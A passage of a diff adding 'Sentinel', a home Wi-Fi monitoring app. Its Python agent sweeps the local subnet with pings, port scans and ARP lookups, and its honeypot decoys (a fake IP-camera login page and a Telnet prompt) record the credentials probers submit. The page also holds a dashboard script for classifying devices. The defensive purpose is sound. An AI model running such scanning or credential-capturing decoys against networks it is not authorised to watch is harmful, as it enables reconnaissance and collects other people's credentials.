+    body { font-family: Arial, sans-serif; background: #0f172a; color: #f8fafc; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
+    .card { background: #1e293b; border: 1px solid #334155; border-radius: 12px; padding: 28px; width: 320px; box-shadow: 0 10px 30px rgba(0,0,0,0.4); }
+    h2 { margin: 0 0 6px; font-size: 18px; }
+    p { margin: 0 0 18px; font-size: 12px; color: #94a3b8; }
+    label { display: block; font-size: 12px; margin-bottom: 4px; color: #cbd5e1; }
+    input { width: 100%; box-sizing: border-box; padding: 9px 10px; margin-bottom: 12px; border-radius: 6px; border: 1px solid #475569; background: #0f172a; color: #fff; }
+    button { width: 100%; padding: 10px; border: none; border-radius: 6px; background: #2563eb; color: #fff; font-weight: bold; cursor: pointer; }
+    .msg { margin-top: 12px; font-size: 12px; color: #f87171; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>SmartCam Pro NVR v2.4</h2>
+    <p>IP Camera Administration Panel (RTSP/HTTP)</p>
+    <form method="POST" action="/login">
+      <label>Username</label>
+      <input name="username" value="admin" required />
+      <label>Password</label>
+      <input name="password" type="password" placeholder="Enter device password" required />
+      <button type="submit">Sign In</button>
+    </form>
+    __MSG__
+  </div>
+</body>
+</html>
+"""
+
+
+class DecoyHttpHandler(BaseHTTPRequestHandler):
+    def _cors(self):
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.send_header("Access-Control-Allow-Methods", "GET, POST, OPTIONS")
+        self.send_header("Access-Control-Allow-Headers", "*")
+        self.send_header("Access-Control-Allow-Private-Network", "true")
+
+    def do_OPTIONS(self):
+        self.send_response(204)
+        self._cors()
+        self.end_headers()
+
+    def do_GET(self):
+        src_ip = self.client_address[0]
+        ua = self.headers.get("User-Agent", "Unknown")[:48]
+        record_honeypot_event("HTTP", src_ip, f"GET {self.path} (UA: {ua})")
+        html = DECOY_LOGIN_HTML.replace("__MSG__", "").encode("utf-8")
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(html)))
+        self._cors()
+        self.end_headers()
+        self.wfile.write(html)
+
+    def do_POST(self):
+        src_ip = self.client_address[0]
+        length = int(self.headers.get("Content-Length", "0") or "0")
+        raw_body = self.rfile.read(min(length, 2048)).decode("utf-8", errors="replace")
+        parsed = parse_qs(raw_body)
+        user = parsed.get("username", ["?"])[0][:40]
+        pwd = parsed.get("password", ["?"])[0][:40]
+        record_honeypot_event("HTTP", src_ip, f"POST {self.path} — Captured credentials: {user} / {pwd}")
+        html = DECOY_LOGIN_HTML.replace(
+            "__MSG__",
+            '<div class="msg">Authentication failed. Unauthorized attempt logged.</div>'
+        ).encode("utf-8")
+        self.send_response(401)
+        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(html)))
+        self._cors()
+        self.end_headers()
+        self.wfile.write(html)
+
+    def log_message(self, format, *args):
+        return
+
+
+def start_decoy_http():
+    try:
+        srv = ThreadingHTTPServer(("0.0.0.0", DECOY_HTTP_PORT), DecoyHttpHandler)
+        honeypot_active_ports.append(DECOY_HTTP_PORT)
+        srv.serve_forever()
+    except Exception as exc:
+        print(f"[Honeypot HTTP Warning] {exc}")
+
+
+def handle_telnet_client(conn, addr):
+    src_ip = addr[0]
+    try:
+        conn.settimeout(6.0)
+        record_honeypot_event("TELNET", src_ip, f"Connected to decoy IoT Telnet shell (:{DECOY_TELNET_PORT})")
+        conn.sendall(b"SmartCam-Linux BusyBox v1.31.1\r\nlogin: ")
+        user = conn.recv(256).decode("utf-8", errors="replace").strip()
+        if user:
+            conn.sendall(b"Password: ")
+            pwd = conn.recv(256).decode("utf-8", errors="replace").strip()
+            record_honeypot_event("TELNET", src_ip, f"Captured Telnet login: {user[:32]} / {pwd[:32]}")
+            conn.sendall(b"\r\nLogin incorrect\r\n")
+    except Exception:
+        pass
+    finally:
+        try:
+            conn.close()
+        except Exception:
+            pass
+
+
+def start_decoy_tcp(port, service_name):
+    try:
+        srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        srv.bind(("0.0.0.0", port))
+        srv.listen(16)
+        honeypot_active_ports.append(port)
+        while True:
+            conn, addr = srv.accept()
+            if service_name == "TELNET":
+                threading.Thread(target=handle_telnet_client, args=(conn, addr), daemon=True).start()
+            else:
+                try:
+                    conn.settimeout(2.0)
+                    data = conn.recv(256)
+                    preview = repr(data[:40]) if data else "TCP SYN/Connect probe"
+                    record_honeypot_event(service_name, addr[0], f"Probe on :{port} — {preview}")
+                except Exception:
+                    record_honeypot_event(service_name, addr[0], f"TCP connect probe on :{port}")
+                finally:
+                    try:
+                        conn.close()
+                    except Exception:
+                        pass
+    except Exception as exc:
+        print(f"[Honeypot {service_name} Warning] {exc}")
+
+
+def get_local_ip_and_prefix():
+    """Detect active local IPv4 address and /24 subnet prefix."""
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        s.connect(("8.8.8.8", 80))
+        local_ip = s.getsockname()[0]
+    except Exception:
+        local_ip = "192.168.1.100"
+    finally:
+        try:
+            s.close()
+        except Exception:
+            pass
+
+    parts = local_ip.split(".")
+    prefix = ".".join(parts[:3]) if len(parts) == 4 else "192.168.1"
+    return local_ip, prefix
+
+
+def ping_host(ip):
+    """Send a single fast ICMP ping and return (ip, rtt_ms or None)."""
+    start = time.perf_counter()
+    try:
+        cmd = (
+            ["ping", "-n", "1", "-w", "150", ip]
+            if sys.platform.startswith("win")
+            else ["ping", "-c", "1", "-W", "1", ip]
+        )
+        res = subprocess.run(
+            cmd,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=CREATE_NO_WINDOW
+        )
+        if res.returncode == 0:
+            return ip, round((time.perf_counter() - start) * 1000, 1)
+    except Exception:
+        pass
+    return ip, None
+
+
+def scan_ports(ip):
+    """Fast TCP connect check on common IoT/risk and device-type ports."""
+    open_ports = []
+    for port in CHECK_PORTS:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(0.12)
+        try:
+            if sock.connect_ex((ip, port)) == 0:
+                open_ports.append(port)
+        except Exception:
+            pass
+        finally:
+            try:
+                sock.close()
+            except Exception:
+                pass
+    return open_ports
+
+
+def resolve_hostname(ip):
+    """Fast cached reverse-DNS hostname lookup to identify device names."""
+    now = time.time()
+    cached = hostname_cache.get(ip)
+    if cached and (now - cached["ts"]) < 120:
+        return cached["name"]
+    name = ""
+    try:
+        host, _, _ = socket.gethostbyaddr(ip)
+        if host and host != ip:
+            name = host.split(".")[0]
+    except Exception:
+        name = ""
+    hostname_cache[ip] = {"name": name, "ts": now}
+    return name
+
+
+def parse_arp_table(subnet_prefix):
+    """Run arp -a and extract valid IP -> MAC mappings on the active subnet."""
+    entries = {}
+    try:
+        output = subprocess.check_output(
+            ["arp", "-a"],
+            stderr=subprocess.DEVNULL,
+            text=True,
+            creationflags=CREATE_NO_WINDOW
+        )
+        pattern = re.compile(
+            r"(\d{1,3}(?:\.\d{1,3}){3})\s+([0-9a-fA-F]{2}(?:[-:][0-9a-fA-F]{2}){5})"
+        )
+        for line in output.splitlines():
+            match = pattern.search(line)
+            if not match:
+                continue
+            ip = match.group(1)
+            mac = match.group(2).replace("-", ":").upper()
+            if mac in ("FF:FF:FF:FF:FF:FF", "00:00:00:00:00:00"):
+                continue
+            try:
+                first_octet = int(ip.split(".")[0])
+            except ValueError:
+                continue
+            if first_octet >= 224 or ip.endswith(".255"):
+                continue
+            if ip.startswith(subnet_prefix + ".") or ip.startswith("192.168.137."):
+                entries[ip] = mac
+    except Exception:
+        pass
+    return entries
+
+
+def background_scanner():
+    """Continuously scan the active Wi-Fi/hotspot subnet every SCAN_INTERVAL seconds."""
+    while True:
+        try:
+            local_ip, prefix = get_local_ip_and_prefix()
+            targets = [f"{prefix}.{i}" for i in range(1, 255)]
+
+            # Also include active Windows Mobile Hotspot clients (192.168.137.x) if present
+            if prefix != "192.168.137":
+                existing_arp = parse_arp_table(prefix)
+                for h_ip in existing_arp.keys():
+                    if h_ip.startswith("192.168.137.") and h_ip not in targets:
+                        targets.append(h_ip)
+
+            latencies = {}
+            with ThreadPoolExecutor(max_workers=40) as pool:
+                for ip, rtt in pool.map(ping_host, targets):
+                    if rtt is not None:
+                        latencies[ip] = rtt
+
+            arp_entries = parse_arp_table(prefix)
+            now = time.time()
+            discovered_ips = list(arp_entries.keys())
+
+            ports_map = {}
+            hostnames_map = {}
+            with ThreadPoolExecutor(max_workers=20) as pool:
+                port_results = pool.map(lambda ip: (ip, scan_ports(ip)), discovered_ips)
+                for ip, open_ports in port_results:
+                    ports_map[ip] = open_ports
+            with ThreadPoolExecutor(max_workers=20) as pool:
+                host_results = pool.map(lambda ip: (ip, resolve_hostname(ip)), discovered_ips)
+                for ip, hname in host_results:
+                    hostnames_map[ip] = hname
+
+            devices = []
+            for ip, mac in arp_entries.items():
+                if mac not in device_history:
+                    device_history[mac] = {"first_seen": now}
+                devices.append({
+                    "ip": ip,
+                    "mac": mac,
+                    "hostname": hostnames_map.get(ip, ""),
+                    "ports": ports_map.get(ip, []),
+                    "latency_ms": latencies.get(ip, 12.0),
+                    "first_seen": device_history[mac]["first_seen"],
+                    "last_seen": now
+                })
+
+            devices.sort(key=lambda d: [int(x) for x in d["ip"].split(".")])
+
+            with state_lock:
+                latest_snapshot["status"] = "ok"
+                latest_snapshot["scan_ready"] = True
+                latest_snapshot["local_ip"] = local_ip
+                latest_snapshot["subnet"] = f"{prefix}.0/24"
+                latest_snapshot["timestamp"] = now
+                latest_snapshot["devices"] = devices
+                with honeypot_lock:
+                    latest_snapshot["honeypot"] = {
+                        "active": len(honeypot_active_ports) > 0,
+                        "ports": sorted(list(set(honeypot_active_ports))),
+                        "events": list(honeypot_events)
+                    }
+
+        except Exception as exc:
+            print(f"[Sentinel Scanner Warning] {exc}")
+
+        time.sleep(SCAN_INTERVAL)
+
+
+class SentinelHandler(BaseHTTPRequestHandler):
+    def _send_cors_headers(self):
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.send_header("Access-Control-Allow-Methods", "GET, POST, OPTIONS")
+        self.send_header("Access-Control-Allow-Headers", "*")
+        self.send_header("Access-Control-Allow-Private-Network", "true")
+
+    def _send_json(self, code, payload):
+        body = json.dumps(payload).encode("utf-8")
+        self.send_response(code)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self._send_cors_headers()
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_OPTIONS(self):
+        self.send_response(204)
+        self._send_cors_headers()
+        self.end_headers()
+
+    def do_GET(self):
+        if self.path == "/api/devices":
+            with state_lock:
+                payload = dict(latest_snapshot)
+                with honeypot_lock:
+                    payload["honeypot"] = {
+                        "active": len(honeypot_active_ports) > 0,
+                        "ports": sorted(list(set(honeypot_active_ports))),
+                        "events": list(honeypot_events)
+                    }
+            self._send_json(200, payload)
+        elif self.path == "/api/honeypot/clear":
+            with honeypot_lock:
+                honeypot_events.clear()
+            self._send_json(200, {"status": "cleared"})
+        elif self.path == "/api/health":
+            self._send_json(200, {
+                "status": "ok",
+                "service": "Sentinel Windows Scanner",
+                "honeypot_ports": sorted(list(set(honeypot_active_ports))),
+                "timestamp": time.time()
+            })
+        else:
+            self._send_json(404, {"error": "Not found"})
+
+    def log_message(self, format, *args):
+        return
+
+
+if __name__ == "__main__":
+    print("====================================================")
+    print("  Sentinel - Windows Wi-Fi Scanner + Live Honeypot")
+    print(f"  Dashboard API:  http://{HOST}:{PORT}/api/devices")
+    print(f"  Decoy Listeners: HTTP :{DECOY_HTTP_PORT} | Telnet :{DECOY_TELNET_PORT} | MQTT :{DECOY_MQTT_PORT}")
+    print("  Keep this window open while using Sentinel.")
+    print("====================================================")
+    threading.Thread(target=start_decoy_http, daemon=True).start()
+    threading.Thread(target=start_decoy_tcp, args=(DECOY_TELNET_PORT, "TELNET"), daemon=True).start()
+    threading.Thread(target=start_decoy_tcp, args=(DECOY_MQTT_PORT, "MQTT"), daemon=True).start()
+    threading.Thread(target=background_scanner, daemon=True).start()
+    server = ThreadingHTTPServer((HOST, PORT), SentinelHandler)
+    try:
+        server.serve_forever()
+    except KeyboardInterrupt:
+        print("\nStopping Sentinel scanner...")
+        server.server_close()
+  </script>
+
+  <script type="text/plain" id="start-bat-source">@echo off
+title Sentinel - Windows Wi-Fi Scanner
+echo Starting Sentinel Windows Wi-Fi Scanner...
+echo.
+where python >nul 2>nul
+if %errorlevel%==0 (
+    python "%~dp0agent.py"
+    goto end
+)
+where py >nul 2>nul
+if %errorlevel%==0 (
+    py -3 "%~dp0agent.py"
+    goto end
+)
+echo [ERROR] Python 3 was not found on this PC.
+echo Please install Python 3 from https://www.python.org/downloads/
+:end
+echo.
+pause
+  </script>
+
+  <!-- ==================== MAIN APPLICATION JAVASCRIPT ==================== -->
+  <script>
+    (function () {
+      'use strict';
+
+      // -------------------- CONFIGURATION & STORAGE KEYS --------------------
+      const LOCAL_AGENT_BASE = 'http://127.0.0.1:5000';
+      const LOCAL_AGENT_URL = LOCAL_AGENT_BASE + '/api/devices';
+      const STORAGE_TRUSTED = 'sentinel_trusted_macs_v2';
+      const STORAGE_TRAPPED = 'sentinel_trapped_macs_v2';
+      const STORAGE_SCORES = 'sentinel_trust_scores_v2';
+      const STORAGE_HISTORY = 'sentinel_mac_history_v2';
+      const STORAGE_TYPE_OVERRIDES = 'sentinel_type_overrides_v2';
+      const STORAGE_CUSTOM_META = 'sentinel_custom_meta_v2';
+      const OUI_DB = {
+        '00:1A:2B': 'TP-Link Technologies',
+        '50:C7:BF': 'TP-Link Technologies',
+        'C0:25:E9': 'TP-Link Technologies',
+        '14:CC:20': 'TP-Link Smart Home',
+        '70:4F:57': 'TP-Link Router',
+        '00:14:6C': 'Netgear Router',
+        '20:4E:7F': 'Netgear Router',
+        '00:1E:58': 'D-Link Corporation',
+        '00:1B:2F': 'Cisco Systems',
+        'E8:9F:80': 'Ubiquiti Networks',
+        'F0:18:98': 'Apple, Inc.',
+        'AC:BC:32': 'Apple, Inc.',
+        '3C:22:FB': 'Apple, Inc.',
+        'D8:BB:2C': 'Apple, Inc.',
+        '28:6A:BA': 'Apple, Inc.',
+        'A4:5E:60': 'Apple, Inc.',
+        '00:17:F2': 'Apple, Inc.',
+        '5C:F9:38': 'Apple, Inc.',
+        'BC:76:5E': 'Samsung Electronics',
+        'CC:07:AB': 'Samsung Electronics',
+        'F4:42:8F': 'Samsung Electronics',
+        '88:32:9B': 'Samsung Electronics',
+        'D0:22:BE': 'Samsung Electronics',
+        '34:23:BA': 'Samsung Electronics',
+        '94:65:2D': 'OnePlus Technology',
+        'C0:EE:FB': 'OnePlus Technology',
+        '48:E2:44': 'Xiaomi Communications',
+        '64:CC:2E': 'Xiaomi Communications',
+        '78:11:DC': 'Xiaomi Smart Home',
+        '8C:DE:F9': 'Vivo Mobile',
+        'A4:3D:78': 'OPPO Mobile',
+        'C8:F7:50': 'Realme Mobile',
+        '60:BE:B5': 'Motorola Mobility',
+        '3C:5A:B4': 'Google, Inc.',
+        'F4:F5:D8': 'Google Nest',
+        'A8:23:FE': 'LG Electronics (Smart TV)',
+        '00:E0:91': 'LG Electronics (Smart TV)',
+        '04:5D:4B': 'Sony Corporation (Bravia)',
+        'AC:9B:0A': 'Sony Corporation',
+        'DC:3A:5E': 'Roku, Inc.',
+        'C8:3A:6B': 'Roku, Inc.',
+        '28:76:CD': 'TCL Electronics (TV)',
+        'DC:A6:32': 'Raspberry Pi Foundation',
+        'B8:27:EB': 'Raspberry Pi Foundation',
+        'E4:5F:01': 'Raspberry Pi Foundation',
+        '24:6F:28': 'Espressif Inc. (ESP32)',
+        '30:AE:A4': 'Espressif Inc. (ESP32)',
+        'A4:CF:12': 'Espressif Inc. (ESP8266)',
+        '7C:9E:BD': 'Espressif Inc. (ESP32)',
+        '10:D5:61': 'Tuya Smart IoT',
+        '44:19:B6': 'Hikvision Digital (IP Cam)',
+        '2C:AA:8E': 'Wyze Labs (Smart Cam)',
+        '34:3E:A4': 'Ring LLC (Smart Doorbell)',
+        '44:65:0D': 'Amazon Technologies',
+        'FC:A6:67': 'Amazon Echo / IoT',
+        '00:1B:44': 'Intel Corporate',
+        '3C:97:0E': 'Intel Corporate',
+        '8C:8D:28': 'Intel Corporate',
+        'A4:C3:F0': 'Intel Corporate',
+        'D4:3D:7E': 'Intel Corporate',
+        '00:24:D7': 'Intel Wi-Fi',
+        '00:E0:4C': 'Realtek Semiconductor',
+        '52:54:00': 'Realtek / Virtual NIC',
+        '18:03:73': 'Dell Inc.',
+        'F8:B1:56': 'Dell Inc.',
+        '3C:D9:2B': 'Hewlett Packard (HP)',
+        'B4:B5:2F': 'Hewlett Packard (HP)',
+        '54:EE:75': 'Lenovo Group',
+        '2C:56:DC': 'ASUSTeK Computer',
+        '00:26:B6': 'Acer Incorporated',
+        '00:50:F2': 'Microsoft Corporation',
+        '00:0C:E7': 'MediaTek Inc.',
+        '00:A0:C6': 'Qualcomm Inc.',
+        '00:00:85': 'Canon Inc. (Printer)',
+        '00:26:AB': 'Seiko Epson (Printer)',
+        '00:80:77': 'Brother Industries (Printer)',
+        '00:0C:29': 'VMware, Inc.',
+        '08:00:27': 'Oracle VirtualBox'
+      };
+
+      // -------------------- DEVICE TYPE METADATA & ICONS --------------------
+      const DEVICE_TYPES = {
+        mobile: {
+          label: 'Mobile',
+          badgeCls: 'bg-sky-50 text-sky-700 border-sky-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="7" y="2" width="10" height="20" rx="2"/><path stroke-linecap="round" d="M12 18h.01"/></svg>'
+        },
+        smart_tv: {
+          label: 'Smart TV',
+          badgeCls: 'bg-purple-50 text-purple-700 border-purple-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="13" rx="2"/><path stroke-linecap="round" d="M8 21h8m-4-4v4"/></svg>'
+        },
+        desktop: {
+          label: 'Desktop / Laptop',
+          badgeCls: 'bg-blue-50 text-blue-700 border-blue-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="12" rx="2"/><path stroke-linecap="round" d="M2 20h20"/></svg>'
+        },
+        router: {
+          label: 'Router / Gateway',
+          badgeCls: 'bg-teal-50 text-teal-700 border-teal-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><rect x="2" y="14" width="20" height="6" rx="2"/><path stroke-linecap="round" d="M6 17h.01M10 17h.01M12 14V6m-4 3a5.5 5.5 0 018 0"/></svg>'
+        },
+        iot: {
+          label: 'Smart IoT',
+          badgeCls: 'bg-orange-50 text-orange-700 border-orange-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"/><path stroke-linecap="round" d="M12 2v3m0 14v3M4.93 4.93l2.12 2.12m9.9 9.9l2.12 2.12M2 12h3m14 0h3M4.93 19.07l2.12-2.12m9.9-9.9l2.12-2.12"/></svg>'
+        },
+        printer: {
+          label: 'Printer',
+          badgeCls: 'bg-slate-100 text-slate-700 border-slate-300',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 9V3h12v6M6 18H4a2 2 0 01-2-2v-5a2 2 0 012-2h16a2 2 0 012 2v5a2 2 0 01-2 2h-2M6 14h12v7H6v-7z"/></svg>'
+        },
+        unknown: {
+          label: 'Unknown Device',
+          badgeCls: 'bg-slate-100 text-slate-600 border-slate-200',
+          icon: '<svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path stroke-linecap="round" d="M9.5 9.5a2.5 2.5 0 015 0c0 1.5-2.5 2-2.5 3.5m0 3.5h.01"/></svg>'
+        }
+      };
+
+      // -------------------- APPLICATION STATE --------------------
+      let isLiveMode = false;
+      let liveBaselineSeeded = false;
+      let consecutivePollFailures = 0;
+      let lastChimeAt = 0;
+      let sharedAudioCtx = null;
+      let notificationsEnabled = false;
+      let autoTrapEnabled = false;
+      let topologyExpanded = true;
+      let currentFilter = 'all';
+      let currentTypeFilter = 'all';
+      let selectedMac = null;
+      let lastInspectorInputMac = null;
+      let alertDeviceMac = null;
+      let simCounter = 0;
+
+      let trustedMacs = loadJson(STORAGE_TRUSTED, [
+        '70:4F:57:11:22:01',
+        'A4:C3:F0:44:88:12',
+        '3C:22:FB:90:11:34',
+        'A8:23:FE:55:19:02'
+      ]);
+      let trappedMacs = loadJson(STORAGE_TRAPPED, []);
+      let savedScores = loadJson(STORAGE_SCORES, {});
+      let macHistory = loadJson(STORAGE_HISTORY, {});
+      let typeOverrides = loadJson(STORAGE_TYPE_OVERRIDES, {});
+      let customMeta = loadJson(STORAGE_CUSTOM_META, {});
+      let seenMacs = new Set();
+      let absentScanCounts = {};
+      let notifiedCooldown = {};
+      const NOTIF_COOLDOWN_MS = 20 * 1000;
+      let honeypotLogs = {};
+      let liveHoneypotEvents = [];
+      let liveHoneypotInfo = { active: false, ports: [8888, 2323, 18830] };
+      let hpViewMode = 'device';
+      let probeCounter = 0;
+      let devices = [];
+
+      // -------------------- DEMO MODE INITIAL DATA (6 DEVICES) --------------------
+      function getInitialDemoDevices() {
+        const now = Date.now() / 1000;
+        return [
+          {
+            ip: '192.168.1.1',
+            mac: '70:4F:57:11:22:01',
+            hostname: 'TPLink-Router',
+            label: 'Home Wi-Fi Router (Gateway)',
+            ports: [80, 443],
+            latency_ms: 2.1,
+            first_seen: now - 7200,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.14',
+            mac: 'A4:C3:F0:44:88:12',
+            hostname: 'DESKTOP-WIN11',
+            label: 'My Windows Laptop',
+            ports: [135, 445],
+            latency_ms: 1.4,
+            first_seen: now - 3600,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.22',
+            mac: '3C:22:FB:90:11:34',
+            hostname: 'iPhone-15',
+            label: 'My Smartphone',
+            ports: [62078],
+            latency_ms: 8.5,
+            first_seen: now - 1800,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.33',
+            mac: 'A8:23:FE:55:19:02',
+            hostname: 'LGwebOSTV',
+            label: 'Living Room LG Smart TV',
+            ports: [8008, 8009],
+            latency_ms: 6.8,
+            first_seen: now - 1200,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.45',
+            mac: '78:11:DC:3A:77:09',
+            hostname: 'esp-smartplug',
+            label: 'Smart Plug (Bedroom)',
+            ports: [80],
+            latency_ms: 19.2,
+            first_seen: now - 600,
+            last_seen: now
+          },
+          {
+            ip: '192.168.1.108',
+            mac: '02:9F:4C:88:1A:FE',
+            hostname: 'ipcam-08',
+            label: 'Unknown IP Camera',
+            ports: [23, 554, 8080],
+            latency_ms: 142.0,
+            first_seen: now - 45,
+            last_seen: now
+          }
+        ];
+      }
+
+      // -------------------- SAFE HELPERS --------------------
+      function loadJson(key, fallback) {
+        try {
+          const raw = localStorage.getItem(key);
+          return raw ? JSON.parse(raw) : fallback;
+        } catch (e) {
+          return fallback;
+        }
+      }
+
+      function saveJson(key, value) {
+        try {
+          localStorage.setItem(key, JSON.stringify(value));
+        } catch (e) {
+          // Ignore storage quota or private mode errors
+        }
+      }
+
+      function escapeHtml(str) {
+        return String(str == null ? '' : str)
+          .replace(/&/g, '&amp;')
+          .replace(/</g, '&lt;')
+          .replace(/>/g, '&gt;')
+          .replace(/"/g, '&quot;');
+      }
+
+      function isRandomizedMac(mac) {
+        const clean = String(mac || '').toUpperCase().replace(/-/g, ':');
+        const firstByte = parseInt(clean.slice(0, 2), 16);
+        if (isNaN(firstByte)) return false;
+        return (firstByte & 2) === 2;
+      }
+
+      function lookupVendor(mac) {
+        const clean = String(mac || '').toUpperCase().replace(/-/g, ':');
+        const prefix = clean.slice(0, 8);
+        if (OUI_DB[prefix]) return OUI_DB[prefix];
+        if (isRandomizedMac(clean)) return 'Unknown (Randomized MAC)';
+        return 'Unregistered Vendor';
+      }
+
+      function formatTime(dateObj) {
+        try {
+          return dateObj.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+        } catch (e) {
+          return 'Just now';
+        }
+      }
+
+      // -------------------- MULTI-SIGNAL DEVICE TYPE CLASSIFIER --------------------
+      function classifyDeviceType(raw, vendor, randomized) {
+        const mac = String(raw.mac || '').toUpperCase();
+        if (typeOverrides[mac] && DEVICE_TYPES[typeOverrides[mac]]) {
+          return { key: typeOverrides[mac], note: 'Manual Override', isOverridden: true };
+        }
+
+        const host = String(raw.hostname || raw.label || '').toLowerCase();
+        const vend = String(vendor || '').toLowerCase();
+        const ports = Array.isArray(raw.ports) ? raw.ports : [];
+        const ip = String(raw.ip || '');
+
+        // 1. Hostname keyword matching
+        if (/iphone|ipad|android|galaxy|pixel|redmi|oneplus|vivo|oppo|realme|poco|phone|mobile/.test(host)) {
+          return { key: 'mobile', note: 'Hostname match', isOverridden: false };
+        }
+        if (/smarttv|webos|tizen|bravia|chromecast|firetv|roku|appletv|\btv\b/.test(host)) {
+          return { key: 'smart_tv', note: 'Hostname match', isOverridden: false };
+        }
+        if (/desktop|laptop|macbook|imac|thinkpad|inspiron|pavilion|zenbook|windows|\bpc\b/.test(host)) {
+          return { key: 'desktop', note: 'Hostname match', isOverridden: false };
+        }
+        if (/router|gateway|tplink|netgear|dlink|jio|airtel/.test(host)) {
+          return { key: 'router', note: 'Hostname match', isOverridden: false };
+        }
+        if (/ipcam|\bcam\b|esp|tuya|bulb|plug|sensor|echo|alexa|nest|raspberry/.test(host)) {
+          return { key: 'iot', note: 'Hostname match', isOverridden: false };
+        }
+        if (/printer|laserjet|deskjet|canon|epson|brother/.test(host)) {
+          return { key: 'printer', note: 'Hostname match', isOverridden: false };
+        }
+
+        // 2. Open port fingerprints
+        if (ports.indexOf(9100) !== -1) return { key: 'printer', note: 'Port 9100', isOverridden: false };
+        if (ports.indexOf(62078) !== -1) return { key: 'mobile', note: 'Port 62078', isOverridden: false };
+        if (ports.some(function (p) { return p === 8008 || p === 8009 || p === 8060 || p === 9080; })) {
+          return { key: 'smart_tv', note: 'Smart TV port', isOverridden: false };
+        }
+        if (ports.some(function (p) { return p === 135 || p === 445 || p === 3389; })) {
+          return { key: 'desktop', note: 'Desktop port', isOverridden: false };
+        }
+        if (ports.some(function (p) { return p === 554 || p === 1883 || p === 23; })) {
+          return { key: 'iot', note: 'IoT/Camera port', isOverridden: false };
+        }
+
+        // 3. Gateway IP check (.1)
+        if (/\.1$/.test(ip)) return { key: 'router', note: 'Gateway IP', isOverridden: false };
+
+        // 4. OUI Vendor heuristics
+        if (/canon|epson|brother/.test(vend)) return { key: 'printer', note: 'Vendor OUI', isOverridden: false };
+        if (/lg electronics|sony|roku|tcl/.test(vend)) return { key: 'smart_tv', note: 'Vendor OUI', isOverridden: false };
+        if (/tp-link router|netgear|d-link|cisco|ubiquiti/.test(vend)) return { key: 'router', note: 'Vendor OUI', isOverridden: false };
+        if (/espressif|tuya|hikvision|wyze|ring|raspberry|amazon echo|google nest|smart home/.test(vend)) {
+          return { key: 'iot', note: 'Vendor OUI', isOverridden: false };
+        }
+        if (/dell|hewlett packard|lenovo|intel|asus|acer|realtek|microsoft|vmware|virtualbox/.test(vend)) {
+          return { key: 'desktop', note: 'Vendor OUI', isOverridden: false };
+        }
+        if (/apple|samsung|oneplus|xiaomi|vivo|oppo|realme|motorola|google/.test(vend)) {
+          return { key: 'mobile', note: 'Vendor OUI', isOverridden: false };
+        }
+
+        // 5. Randomized MAC fallback (modern phones default to private MACs)
+        if (randomized) {
+          return { key: 'mobile', note: 'Private MAC', isOverridden: false };
+        }
+
+        return { key: 'unknown', note: 'Unclassified', isOverridden: false };
+      }
+
+      // -------------------- AI RISK & NOVELTY ENGINE --------------------
+      function evaluateDevices(rawList) {
+        const list = Array.isArray(rawList) ? rawList : [];
+        const macToIps = {};
+        list.forEach(function (d) {
+          if (!d || !d.mac) return;
+          const m = String(d.mac).toUpperCase();
+          if (!macToIps[m]) macToIps[m] = [];
+          if (macToIps[m].indexOf(d.ip) === -1) macToIps[m].push(d.ip);
+        });
+
+        return list.filter(function (d) { return d && d.mac && d.ip; }).map(function (raw) {
+          const mac = String(raw.mac).toUpperCase();
+          const vendor = lookupVendor(mac);
+          const randomized = isRandomizedMac(mac);
+          const isTrusted = trustedMacs.indexOf(mac) !== -1;
+          const isTrapped = trappedMacs.indexOf(mac) !== -1;
+          const ports = Array.isArray(raw.ports) ? raw.ports : [];
+          const latency = typeof raw.latency_ms === 'number' ? raw.latency_ms : 15;
+          const hostname = raw.hostname || '';
+          const rawLabel = typeof raw.rawLabel === 'string' ? raw.rawLabel : (raw.label || '');
+          const meta = customMeta[mac] || {};
+          const nickname = (meta.nickname || '').trim();
+          const note = (meta.note || '').trim();
+          const typeResult = classifyDeviceType(
+            { mac: mac, ip: raw.ip, hostname: hostname, label: rawLabel, ports: ports },
+            vendor,
+            randomized
+          );
+          const typeMeta = DEVICE_TYPES[typeResult.key] || DEVICE_TYPES.unknown;
+          const prev = macHistory[mac];
+          let driftAlert = false;
+          const driftReasons = [];
+
+          if (macToIps[mac] && macToIps[mac].length > 1) {
+            driftAlert = true;
+            driftReasons.push('Duplicate MAC detected across multiple IPs (' + macToIps[mac].join(', ') + ').');
+          }
+          if (prev) {
